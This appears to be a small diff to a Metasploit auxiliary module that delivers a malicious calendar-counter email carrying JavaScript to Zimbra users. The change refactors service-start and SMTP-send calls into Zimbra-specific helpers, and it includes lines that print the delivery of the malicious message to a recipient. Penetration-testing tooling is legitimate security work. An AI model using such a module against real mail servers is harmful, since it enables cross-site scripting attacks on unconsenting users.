@@ -120,7 +120,7 @@ class MetasploitModule < Msf::Auxiliary
       @callback_error = nil
       @callback_event = Rex::Sync::Event.new(false, false)
       @callback_mutex = Mutex.new
-      start_service('Uri' => { 'MaxRequestBodySize' => 0 })
+      zimbra_xss_start_service(0)
       primer
       datastore['EXIT_ON_CALLBACK'] ? @callback_event.wait(nil) : service.wait
       fail_with(Failure::Unknown, "JavaScript executed, but recording its result failed (#{@callback_error.class})") if @callback_error
@@ -312,8 +312,8 @@ class MetasploitModule < Msf::Auxiliary
     context = message_context
     print_status("Delivering malicious COUNTER UID #{context[:uid]} to #{context[:recipient]}")
     begin
-      response = send_message(build_message(context, javascript).to_s)
-    rescue Msf::Exploit::Remote::SMTPDeliver::SMTPAuthenticationError => e
+      response = zimbra_xss_send_message(build_message(context, javascript).to_s)
+    rescue Msf::Exploit::Remote::HTTP::Zimbra::Xss::SmtpAuthenticationError => e
       fail_with(Failure::NoAccess, e.message)
     rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error, OpenSSL::SSL::SSLError => e
       elog('SMTP delivery was interrupted', error: e)
